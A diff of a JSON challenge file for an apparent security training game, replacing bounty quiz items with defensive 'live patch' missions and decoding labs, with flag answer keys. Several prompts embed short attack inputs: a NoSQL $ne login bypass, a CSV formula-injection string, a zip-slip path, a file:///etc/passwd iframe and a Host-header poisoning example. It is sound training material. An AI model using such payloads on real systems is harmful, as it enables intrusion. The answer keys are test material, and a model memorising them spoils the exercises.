+      "toolHint": "patch",
+      "lesson": "Enforce strict per-code attempt limits and per-IP throttling on every OTP verification endpoint."
     },
     {
       "num": 159,
@@ -3063,18 +5189,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #24: Account Enumeration via Login Errors",
-      "prompt": "Bounty Report #B-24: /login replies \"User not found\" vs \"Wrong password\", allowing attackers to harvest valid customer emails. What should the API return for BOTH cases?",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Bounty #24: Live Negative Cart Quantity Fix",
+      "prompt": "[⚡ LIVE ACTION] Fix negative-quantity business logic manipulation (qty:-5) by enforcing positive integer schema bounds LIVE via \"patch cart positive-qty\"!",
       "answers": [
-        "generic error",
-        "invalid credentials",
-        "same message",
-        "generic message"
+        "fs{patch_cart_qty}"
       ],
-      "hint": "Return one _______ message like \"Invalid credentials\" with uniform timing.",
-      "toolHint": "bounties",
-      "lesson": "Uniform generic authentication errors and consistent hashing latency prevent automated account enumeration."
+      "actionPatterns": [
+        "^patch\\s+cart\\s+positive-qty$"
+      ],
+      "actionExample": "patch cart positive-qty",
+      "hint": "Execute live command: patch cart positive-qty",
+      "toolHint": "patch",
+      "lesson": "Always validate positive integer bounds and compute prices authoritatively server-side."
     },
     {
       "num": 160,
@@ -3083,18 +5213,24 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #25: Missing Rate Limit on OTP Verification",
-      "prompt": "Bounty Report #B-25: A 6-digit login OTP allows unlimited guesses without lockout. What defensive control limits failed attempts per IP and account to stop brute-force guessing?",
+      "missionType": "live-action",
+      "difficultyFeel": "Warmup",
+      "title": "Bounty #25: Live NoSQL Operator Probe & Fix",
+      "prompt": "[⚡ LIVE ACTION] Probe \"curl http://10.10.50.90/api/mongo-login\" (and grep waf.log for 942490) — {\"$ne\":\"\"} bypassed login! Enforce strict string type validation LIVE via \"patch nosql validate-string\"!",
       "answers": [
-        "rate limiting",
-        "rate limit",
-        "lockout",
-        "throttling"
+        "fs{nosql_ne_bypass}",
+        "fs{nosql_op_942}",
+        "fs{patch_nosql_str}"
       ],
-      "hint": "Two words: ____ Limiting (plus exponential backoff / attempt cap).",
-      "toolHint": "bounties",
-      "lesson": "Cap OTP verification at 3–5 attempts per issued code, expire within 5 minutes, and apply per-account + per-IP rate limiting."
+      "actionPatterns": [
+        "^patch\\s+nosql\\s+validate-string$"
+      ],
+      "actionExample": "patch nosql validate-string",
+      "hint": "Step 1: curl http://10.10.50.90/api/mongo-login  |  Step 2: patch nosql validate-string",
+      "toolHint": "patch",
+      "lesson": "Validate primitive scalar types (string/number) via strict schemas before passing input to NoSQL queries."
     },
     {
       "num": 161,
@@ -3103,16 +5239,21 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Crypto",
       "domain": "Codec & Crypto Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Field Ready",
       "title": "Base32 TOTP Seed Artifact Decode",
-      "prompt": "Codec Lab -> An audit recovered a Base32-encoded defensive tag: \"IZJXWQSBKNCTGMS7KJCUCRCZPU======\". Use TerminalDeck's built-in \"b32dec\" tool to decode it!",
+      "prompt": "[CRYPTO LAB] Audit recovered a Base32 defensive tag: \"IZJXWQSBKNCTGMS7KJCUCRCZPU======\". Decode it offline with \"b32dec\"!",
       "answers": [
         "fs{base32_ready}",
         "base32_ready"
       ],
-      "hint": "Run built-in decoder: b32dec <string>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: b32dec <string>",
       "toolHint": "b32dec",
-      "lesson": "RFC 4648 Base32 is widely used for TOTP authenticator seeds, Tor onion addresses, and case-insensitive forensic tags."
+      "lesson": "RFC 4648 Base32 is used for TOTP authenticator seeds, onion addresses, and forensic tokens."
     },
     {
       "num": 162,
@@ -3121,16 +5262,21 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Crypto",
       "domain": "Codec & Crypto Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Warmup",
       "title": "ROT47 Obfuscated Config Recovery",
-      "prompt": "Codec Lab -> A suspicious script obfuscated a service tag using ROT47: \"u$L#~%cf0r{tp#N\". Use TerminalDeck's built-in \"rot47\" tool to decode it!",
+      "prompt": "[CRYPTO LAB] Script obfuscated a service tag using ROT47: \"u$L#~%cf0r{tp#N\". Decode offline via \"rot47\"!",
       "answers": [
         "fs{rot47_clear}",
         "rot47_clear"
       ],
-      "hint": "Run built-in decoder: rot47 <string>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: rot47 <string>",
       "toolHint": "rot47",
-      "lesson": "ROT47 rotates all printable ASCII characters (33-126) by 47 positions and is its own inverse — decode cleanly offline in TTY0!"
+      "lesson": "ROT47 rotates all printable ASCII characters (33-126) by 47 positions and is its own inverse."
     },
     {
       "num": 163,
@@ -3139,16 +5285,21 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Crypto",
       "domain": "Codec & Crypto Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Field Ready",
       "title": "Morse Code Covert Beacon Decode",
-      "prompt": "Codec Lab -> Radio/DNS timing telemetry decoded to Morse: \"... .... .. . .-.. -.. / ..- .--.\". Use TerminalDeck's built-in \"morse-dec\" tool to recover the message!",
+      "prompt": "[CRYPTO LAB] Timing telemetry decoded to Morse: \"... .... .. . .-.. -.. / ..- .--. / .---- -.... ...--\". Decode via \"morse-dec\"!",
       "answers": [
-        "shield up",
-        "shieldup"
+        "shield up 163",
+        "shieldup163"
       ],
-      "hint": "Run built-in decoder: morse-dec <morse>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: morse-dec <morse>",
       "toolHint": "morse-dec",
-      "lesson": "Built-in offline decoders eliminate the risk of pasting sensitive CTF or incident artifacts into untrusted web tools."
+      "lesson": "Offline decoders keep sensitive CTF and incident artifacts inside your machine."
     },
     {
       "num": 164,
@@ -3157,16 +5308,21 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Crypto",
       "domain": "Codec & Crypto Lab",
-      "title": "HTML Entity Escaped Payload Inspection",
-      "prompt": "Codec Lab -> Inspect an HTML-entity-encoded tag captured in WAF logs: \"&#70;&#83;&#123;&#88;&#83;&#83;&#95;&#79;&#75;&#125;\". Run built-in \"htmldec\" to decode it safely!",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Warmup",
+      "title": "WAF HTML-Entity Payload Decode",
+      "prompt": "[WEB/CRYPTO LAB] Inspect \"/var/log/waf.log\" line 1 (\"grep 941100 /var/log/waf.log\") and decode the decimal HTML entities using \"htmldec\"!",
       "answers": [
         "fs{xss_ok}",
         "xss_ok"
       ],
-      "hint": "Run built-in decoder: htmldec <entities>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: grep 941100 /var/log/waf.log -> htmldec <entities>",
       "toolHint": "htmldec",
-      "lesson": "Attackers mix decimal/hex HTML entities to slip past naive regex WAF filters; decode entities before signature analysis."
+      "lesson": "Decode decimal/hex HTML entities before matching payloads against WAF rules."
     },
     {
       "num": 165,
@@ -3175,16 +5331,21 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Crypto",
       "domain": "Codec & Crypto Lab",
-      "title": "Magic Auto-Decoder Reconnaissance",
-      "prompt": "Codec Lab -> Unknown encoded blob intercepted: \"NDY1MzdiNGQ0MTQ3NDk0MzVmNDM0ZjQ0NDU0Mzdk\". Test TerminalDeck's smart \"autodecode\" (or chain b64dec -> hex2txt) to unwrap it automatically!",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Field Ready",
+      "title": "Smart Multi-Layer Auto-Decode Lab",
+      "prompt": "[CRYPTO LAB] Unknown encoded blob intercepted: \"NDY1MzdiNGQ0MTQ3NDk0MzVmNDM0ZjQ0NDU0Mzdk\". Run \"autodecode <blob>\" (or b64dec -> hex2txt) to unwrap it!",
       "answers": [
         "fs{magic_codec}",
         "magic_codec"
       ],
-      "hint": "Run: autodecode <blob> (or b64dec -> hex2txt)",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: autodecode <blob>",
       "toolHint": "autodecode",
-      "lesson": "Automated recursive decoding accelerates SOC alert triage when malware stacks multiple encodings together."
+      "lesson": "Recursive multi-layer auto-decoding speeds up SOC triage on stacked malware strings."
     },
     {
       "num": 166,
@@ -3193,19 +5354,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #26: Business Logic Negative Quantity Cart Bug",
-      "prompt": "Bounty Report #B-26: Submitting {\"item\":\"laptop\",\"qty\":-5} to /api/cart credits $5,000 to the buyer's wallet. What server-side input rule fixes negative-quantity price manipulation?",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Bounty #26: Live Headless PDF Sandbox Isolation",
+      "prompt": "[⚡ LIVE ACTION] An HTML-to-PDF renderer read file:///etc/passwd via iframe! Isolate PDF rendering in an egress-blocked sandbox LIVE via \"patch pdf sandbox\"!",
       "answers": [
-        "positive integer",
-        "validate quantity",
-        "qty > 0",
-        "schema validation",
-        "unsigned integer"
+        "fs{patch_pdf_sandbox}"
       ],
-      "hint": "Enforce strict server-side ________ integer validation (qty >= 1) and recalculate totals strictly on the server.",
-      "toolHint": "bounties",
-      "lesson": "Never trust client-computed prices or unvalidated numeric signs; enforce positive integer bounds and authoritative server pricing."
+      "actionPatterns": [
+        "^patch\\s+pdf\\s+sandbox$"
+      ],
+      "actionExample": "patch pdf sandbox",
+      "hint": "Execute live command: patch pdf sandbox",
+      "toolHint": "patch",
+      "lesson": "Run HTML-to-PDF renderers in ephemeral egress-blocked containers with zero local file:// access."
     },
     {
       "num": 167,
@@ -3214,19 +5378,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #27: Host Header Password Reset Poisoning",
-      "prompt": "Bounty Report #B-27: Sending \"Host: attacker.tld\" on /forgot-password causes the server to email a reset link pointing to https://attacker.tld/reset?tok=.... How do you stop Host Header injection?",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Bounty #27: Live OAuth PKCE S256 Enforcement",
+      "prompt": "[⚡ LIVE ACTION] Protect mobile/SPA OAuth authorization codes from local URI hijacking LIVE via \"patch oauth pkce=s256\"!",
       "answers": [
-        "hardcode domain",
-        "allowlist host",
-        "configured base url",
-        "server_name",
-        "base url"
+        "fs{patch_oauth_pkce}"
       ],
-      "hint": "Generate email links from a hardcoded/configured ____ URL instead of req.headers.host.",
-      "toolHint": "bounties",
-      "lesson": "Always build password-reset and OAuth callback links from an explicit server config constant, never from client Host headers."
+      "actionPatterns": [
+        "^patch\\s+oauth\\s+pkce(=s256)?$"
+      ],
+      "actionExample": "patch oauth pkce=s256",
+      "hint": "Execute live command: patch oauth pkce=s256",
+      "toolHint": "patch",
+      "lesson": "OAuth 2.1 requires PKCE (S256) on all public clients to stop authorization-code interception."
     },
     {
       "num": 168,
@@ -3235,16 +5402,23 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #28: Stored XSS via SVG File Upload",
-      "prompt": "Bounty Report #B-28: Users can upload \".svg\" avatars served inline with Content-Type: image/svg+xml, allowing embedded <script> execution on your main domain. Which Content-Disposition value forces download instead of inline execution?",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Bounty #28: Live SSTI Template Context Fix",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"grep 949110 /var/log/waf.log\" — Jinja2 evaluated {{7*7}}! Bind user strings strictly as escaped context variables LIVE via \"patch template context-var\"!",
       "answers": [
-        "attachment",
-        "content-disposition: attachment"
+        "fs{ssti_jinja_49}",
+        "fs{patch_ssti_ctx}"
       ],
-      "hint": "10-letter value: Content-Disposition: __________, or convert uploads to raster WebP/PNG on a separate sandbox domain.",
-      "toolHint": "bounties",
-      "lesson": "SVGs are executable XML documents — rasterize user avatars to PNG/WebP or serve uploads from an isolated sandbox domain with attachment headers."
+      "actionPatterns": [
+        "^patch\\s+template\\s+context-var$"
+      ],
+      "actionExample": "patch template context-var",
+      "hint": "Step 1: grep 949110 /var/log/waf.log  |  Step 2: patch template context-var",
+      "toolHint": "patch",
+      "lesson": "Never pass untrusted strings as template source code — pass them exclusively as context data variables."
     },
     {
       "num": 169,
@@ -3253,17 +5427,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #29: JWT Weak Secret Brute-Force Audit",
-      "prompt": "Bounty Report #B-29: An HS256 JWT is signed with the dictionary word \"secret123\", allowing offline forging of admin tokens via hashcat. What minimum bit length should an HS256 signing key have (or switch to RS256/EdDSA)?",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Bounty #29: Live __Host- Cookie Tossing Lock",
+      "prompt": "[⚡ LIVE ACTION] Stop compromised subdomains from overwriting main session cookies by enforcing the host-only __Host- prefix LIVE via \"patch cookie __host-\"!",
       "answers": [
-        "256",
-        "256 bits",
-        "32 bytes"
+        "fs{patch_cookie_host}"
       ],
-      "hint": "Matches the SHA-___ output size in bits.",
-      "toolHint": "bounties",
-      "lesson": "Use at least 256 bits (32 random CSPRNG bytes) for HS256 keys — or asymmetric RS256/EdDSA with rotating JWKS keys."
+      "actionPatterns": [
+        "^patch\\s+cookie\\s+__host-?$"
+      ],
+      "actionExample": "patch cookie __host-",
+      "hint": "Execute live command: patch cookie __host-",
+      "toolHint": "patch",
+      "lesson": "Prefixing critical cookies with __Host- forces browsers to enforce Secure, Path=/, and strict host-only scoping."
     },
     {
       "num": 170,
@@ -3272,19 +5451,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #30: API Excessive Data Exposure (OWASP API3)",
-      "prompt": "Bounty Report #B-30: GET /api/public/comments returns full user objects including passwordHash, homeAddress, and mfaSecret, which the frontend merely hides in CSS. What defensive practice prevents this leak?",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Bounty #30: Live WebSocket Origin Allowlist (CSWSH)",
+      "prompt": "[⚡ LIVE ACTION] Prevent Cross-Site WebSocket Hijacking on wss:// upgrades by strictly validating the Origin header LIVE via \"patch ws check-origin\"!",
       "answers": [
-        "dto",
-        "field allowlist",
-        "serialization filter",
-        "projection",
-        "select specific fields"
+        "fs{patch_ws_origin}"
       ],
-      "hint": "Return explicit allowlisted ___ / response projections instead of raw ORM database entities.",
-      "toolHint": "bounties",
-      "lesson": "Never serialize raw database models straight to JSON; project only explicitly safe public fields in every API response."
+      "actionPatterns": [
+        "^patch\\s+ws\\s+check-origin$"
+      ],
+      "actionExample": "patch ws check-origin",
+      "hint": "Execute live command: patch ws check-origin",
+      "toolHint": "patch",
+      "lesson": "Validate WebSocket handshake Origin headers AND require short-lived anti-CSRF tickets or Bearer tokens."
     },
     {
       "num": 171,
@@ -3293,16 +5475,23 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #31: Broken Function Level Authorization (BFLA)",
-      "prompt": "Bounty Report #B-31: A regular user discovers that sending DELETE /api/admin/users/42 works because the route only checked isAuthenticated() instead of checking admin role. Name this 4-letter OWASP API5 acronym.",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Bounty #31: Live ReDoS Event-Loop Protection",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"grep 920230 /var/log/waf.log\" — catastrophic regex backtracking froze Node for 9.8s! Switch to linear-time RE2/bounded regex LIVE via \"patch regex re2-limit\"!",
       "answers": [
-        "bfla",
-        "broken function level authorization"
+        "fs{redos_backtrack_9840}",
+        "fs{patch_regex_re2}"
       ],
-      "hint": "Broken Function Level Authorization (4 letters).",
-      "toolHint": "bounties",
-      "lesson": "Enforce explicit role/capability RBAC middleware on every administrative route, defaulting to deny-by-default."
+      "actionPatterns": [
+        "^patch\\s+regex\\s+re2-limit$"
+      ],
+      "actionExample": "patch regex re2-limit",
+      "hint": "Step 1: grep 920230 /var/log/waf.log  |  Step 2: patch regex re2-limit",
+      "toolHint": "patch",
+      "lesson": "Avoid nested quantifiers like (a+)+, cap input length, and use linear-time RE2 regex engines."
     },
     {
       "num": 172,
@@ -3311,19 +5500,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #32: CSV Formula Injection in Admin Exports",
-      "prompt": "Bounty Report #B-32: A user sets their profile bio to \"=CMD|' /C calc'!A0\", which executes when staff open the exported CSV report in Excel. How do you neutralize CSV formula cells safely?",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Bounty #32: Live Insecure Deserialization Removal",
+      "prompt": "[⚡ LIVE ACTION] Replace unsafe Python pickle.loads() session cookies with signed data-only JSON LIVE via \"patch session use-json\"!",
       "answers": [
-        "prefix single quote",
-        "escape leading characters",
-        "sanitize =",
-        "quote prefix",
-        "single quote"
+        "fs{patch_session_json}"
       ],
-      "hint": "Prefix any cell starting with =, +, -, or @ with a ______ quote (') or tab character.",
-      "toolHint": "bounties",
-      "lesson": "Neutralize leading =, +, -, @ characters in exported spreadsheets to stop client-side DDE/formula execution on analyst machines."
+      "actionPatterns": [
+        "^patch\\s+session\\s+use-json$"
+      ],
+      "actionExample": "patch session use-json",
+      "hint": "Execute live command: patch session use-json",
+      "toolHint": "patch",
+      "lesson": "Never deserialize untrusted pickle/yaml.load/ObjectInputStream payloads — use strict signed JSON."
     },
     {
       "num": 173,
@@ -3332,16 +5524,23 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #33: Path Traversal Zip Slip Extraction",
-      "prompt": "Bounty Report #B-33: Uploading a ZIP containing \"../../../../etc/cron.d/evil\" overwrites system files during extraction. Name this famous 2-word archive extraction vulnerability (___ Slip).",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Bounty #33: Live GraphQL Batching & Complexity Cap",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"grep graphql /var/log/nginx/access.log\" — 500 aliased login mutations bypassed HTTP rate limits! Enforce query complexity/alias caps LIVE via \"patch graphql complexity-limit\"!",
       "answers": [
-        "zip slip",
-        "path traversal"
+        "fs{gql_batch_500}",
+        "fs{patch_gql_cost}"
       ],
-      "hint": "Two words: ___ Slip.",
-      "toolHint": "bounties",
-      "lesson": "Before writing any extracted archive entry, resolve its canonical realpath and verify path.startsWith(targetDir + path.sep)."
+      "actionPatterns": [
+        "^patch\\s+graphql\\s+complexity-limit$"
+      ],
+      "actionExample": "patch graphql complexity-limit",
+      "hint": "Step 1: grep graphql /var/log/nginx/access.log  |  Step 2: patch graphql complexity-limit",
+      "toolHint": "patch",
+      "lesson": "Enforce GraphQL alias caps, depth/cost limits, and per-resolver rate limiting."
     },
     {
       "num": 174,
@@ -3350,19 +5549,24 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #34: NoSQL Operator Injection ($ne / $gt)",
-      "prompt": "Bounty Report #B-34: Sending JSON {\"user\":\"admin\",\"pass\":{\"$ne\":\"\"}} to a MongoDB login endpoint bypasses authentication because raw req.body objects reach db.findOne(). What fix eliminates NoSQL operator injection?",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Bounty #34: Live Web Cache Deception Hunt & Fix",
+      "prompt": "[⚡ LIVE ACTION] Probe \"curl -i http://10.10.35.60/account/settings/avatar.css\" — private HTML was cached publicly by CDN! Enforce Cache-Control: private, no-store LIVE via \"patch cache no-store\"!",
       "answers": [
-        "type validation",
-        "cast to string",
-        "schema validation",
-        "strip $",
-        "zod"
+        "fs{cache_decept_3560}",
+        "fs{cache_decept_css}",
+        "fs{patch_cache_nostore}"
       ],
-      "hint": "Enforce strict string ____ validation (e.g. typeof pass === \"string\" / Zod schema) so objects like {$ne:\"\"} are rejected.",
-      "toolHint": "bounties",
-      "lesson": "Strictly validate primitive scalar types (string/number) on all incoming JSON fields before passing values to NoSQL queries."
+      "actionPatterns": [
+        "^patch\\s+cache\\s+no-store$"
+      ],
+      "actionExample": "patch cache no-store",
+      "hint": "Step 1: curl -i http://10.10.35.60/account/settings/avatar.css  |  Step 2: patch cache no-store",
+      "toolHint": "patch",
+      "lesson": "Send Cache-Control: private, no-store on authenticated routes and never cache by URL extension alone."
     },
     {
       "num": 175,
@@ -3371,17 +5575,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #35: Unvalidated Webhook Signature Spoofing",
-      "prompt": "Bounty Report #B-35: A payment webhook endpoint \"/api/stripe-hook\" marks orders paid without checking the Stripe-Signature header, letting anyone forge free orders. What cryptographic tag verifies webhook authenticity?",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Bounty #35: Live JWT jku/kid Header Injection Lock",
+      "prompt": "[⚡ LIVE ACTION] In \"/opt/app/jwt_verify.js\", untrusted jku URLs let attackers supply their own signing key! Pin local JWKS LIVE via \"patch jwt ignore-jku\"!",
       "answers": [
-        "hmac",
-        "hmac-sha256",
-        "signature verification"
+        "fs{patch_jwt_nojku}"
       ],
-      "hint": "4-letter keyed hash message authentication code (____-SHA256) verified over the raw request body.",
-      "toolHint": "bounties",
-      "lesson": "Verify raw-body HMAC signatures with constant-time comparison and timestamp replay tolerance on every inbound webhook."
+      "actionPatterns": [
+        "^patch\\s+jwt\\s+ignore-jku$"
+      ],
+      "actionExample": "patch jwt ignore-jku",
+      "hint": "Execute live command: patch jwt ignore-jku",
+      "toolHint": "patch",
+      "lesson": "Never fetch JWT verification keys from client-controlled header URLs (jku/x5u)."
     },
     {
       "num": 176,
@@ -3390,19 +5599,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Crypto",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #36: SSRF via PDF / Headless Chrome HTML-to-PDF",
-      "prompt": "Bounty Report #B-36: An invoice generator renders user HTML inside Headless Chrome, allowing <iframe src=\"file:///etc/passwd\"> to appear inside the downloaded PDF. What Chrome flag/network control isolates PDF workers?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "Bounty #36: Live Hash Identification & Weak Secret Audit",
+      "prompt": "[CRYPTO LAB] Audit weak password hash \"0192023a7bbd73250516f069df18b500\" inside TerminalDeck's offline \"codec\" (select Hash Verify) — submit the weak plaintext password it matches!",
       "answers": [
-        "network isolation",
-        "disable file access",
-        "sandbox",
-        "block local file",
-        "egress firewall"
+        "admin123"
       ],
-      "hint": "Run HTML-to-PDF inside an isolated _______ / container with zero internal network egress and no file:// access.",
-      "toolHint": "bounties",
-      "lesson": "HTML-to-PDF renderers execute arbitrary HTML/JS — isolate them in egress-blocked, non-privileged ephemeral sandboxes."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Open \"codec\" -> paste hash -> click \"Hash Verify\" (or run hashid + test common weak passwords)!",
+      "toolHint": "codec",
+      "lesson": "Unsalted MD5 weak passwords crack in milliseconds — enforce Argon2id and 16+ char random secrets."
     },
     {
       "num": 177,
@@ -3411,16 +5621,21 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Crypto",
       "domain": "Codec & Crypto Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
       "title": "Vigenere Cipher Decryption Lab",
-      "prompt": "Codec Lab -> Intercepted insider note encrypted via Vigenere cipher with key \"CYBER\": \"YFJXVJYUHVHCOWV\". Use built-in \"vigenere-dec CYBER <text>\" to decrypt!",
+      "prompt": "[CRYPTO LAB] Decrypt this Vigenere insider note (key \"CYBER\"): \"YFJXVJYUHVHCOWV\" using \"vigenere-dec CYBER <text>\"!",
       "answers": [
         "whitehatdefense",
         "fs{whitehatdefense}"
       ],
-      "hint": "Run built-in tool: vigenere-dec CYBER <ciphertext>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: vigenere-dec CYBER <ciphertext>",
       "toolHint": "vigenere-dec",
-      "lesson": "Polyalphabetic Vigenere ciphers defeat single-shift Caesar guessing, yet fall quickly once key length and frequency patterns are analyzed."
+      "lesson": "Polyalphabetic Vigenere ciphers fall rapidly once key length and letter frequency are analyzed."
     },
     {
       "num": 178,
@@ -3429,16 +5644,21 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Crypto",
       "domain": "Codec & Crypto Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
       "title": "Repeating-Key XOR Stream Recovery",
-      "prompt": "Codec Lab -> Malware config XORed with repeating ASCII key \"KEY\": \"0d 16 22 06 10 15 1f 0c 06 13 0a 0b 14 0a 12 36\". Decrypt using TerminalDeck's built-in \"xor KEY <hex>\" command!",
+      "prompt": "[CRYPTO LAB] Malware config XORed with repeating ASCII key \"KEY\": \"0d 16 22 06 10 15 1f 0c 06 13 0a 0b 14 0a 12 36\". Decrypt using \"xor KEY <hex>\"!",
       "answers": [
         "fs{multi_xor_ok}",
         "multi_xor_ok"
       ],
-      "hint": "Run built-in tool: xor KEY <hex bytes>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: xor KEY <hex bytes>",
       "toolHint": "xor",
-      "lesson": "Repeating-key XOR is common in commodity malware configs and loaders; use built-in hex/ASCII XOR tooling to extract IOCs fast."
+      "lesson": "Repeating-key XOR is common in commodity malware configs; decode offline without leaking payloads."
     },
     {
       "num": 179,
@@ -3447,16 +5667,21 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Crypto",
       "domain": "Codec & Crypto Lab",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
       "title": "ASCII Decimal Array Reconstruction",
-      "prompt": "Codec Lab -> Obfuscated JavaScript String.fromCharCode() array captured in WAF alert: \"70 83 123 68 69 67 95 79 75 125\". Use built-in \"dec2txt\" to inspect the payload!",
+      "prompt": "[CRYPTO LAB] Obfuscated JS String.fromCharCode() array from WAF alert: \"70 83 123 68 69 67 95 79 75 125\". Run \"dec2txt\" to inspect it!",
       "answers": [
         "fs{dec_ok}",
         "dec_ok"
       ],
-      "hint": "Run built-in tool: dec2txt 70 83 123 68 69 67 95 79 75 125",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: dec2txt 70 83 123 68 69 67 95 79 75 125",
       "toolHint": "dec2txt",
-      "lesson": "Attackers hide XSS and dropper strings inside decimal char-code arrays to dodge literal string rules — decode cleanly with dec2txt."
+      "lesson": "Attackers hide strings in decimal char-code arrays to bypass literal string filters."
     },
     {
       "num": 180,
@@ -3465,16 +5690,21 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Crypto",
       "domain": "Codec & Crypto Lab",
-      "title": "URL + Base64 Double-Decode Triage",
-      "prompt": "Codec Lab -> Suspicious OAuth state parameter intercepted: \"%52%6C%4E%37%54%30%46%56%56%45%68%66%51%30%78%46%51%55%35%39\". Chain \"urldec\" -> \"b64dec\" (or \"autodecode\") to inspect it safely!",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "URL + Base64 Double-Decode OAuth Triage",
+      "prompt": "[CRYPTO LAB] Suspicious OAuth state intercepted: \"%52%6C%4E%37%54%30%46%56%56%45%68%66%51%30%78%46%51%55%35%39\". Chain \"urldec\" -> \"b64dec\" (or \"autodecode\")!",
       "answers": [
         "fs{oauth_clean}",
         "oauth_clean"
       ],
-      "hint": "Run: urldec <str> -> b64dec <out> (or autodecode <str>)",
-      "toolHint": "urldec",
-      "lesson": "OAuth state parameters frequently wrap Base64 inside URL percent-encoding; inspecting them reveals CSRF/open-redirect tampering."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: autodecode <str>",
+      "toolHint": "autodecode",
+      "lesson": "Unwrapping OAuth state layers reveals hidden redirect/CSRF tampering."
     },
     {
       "num": 181,
@@ -3483,17 +5713,23 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Misc",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #37: HTTP Request Smuggling (CL.TE Desync)",
-      "prompt": "Bounty Report #B-37: A front-end proxy honors Content-Length while the back-end honors Transfer-Encoding: chunked, letting attackers smuggle a second request into another user's socket. What modern protocol eliminates classic HTTP/1.1 CL.TE smuggling end-to-end?",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Bounty #37: Live GitHub Actions Pwn-Request Patch",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/opt/app/github-ci.yml\" (\"cat /opt/app/github-ci.yml\") — pull_request_target executes untrusted fork PR code with secrets! Switch to safe read-only PR trigger LIVE via \"patch ci pull_request\"!",
       "answers": [
-        "http/2",
-        "http2",
-        "h2"
+        "fs{ci_pr_safe_2027}",
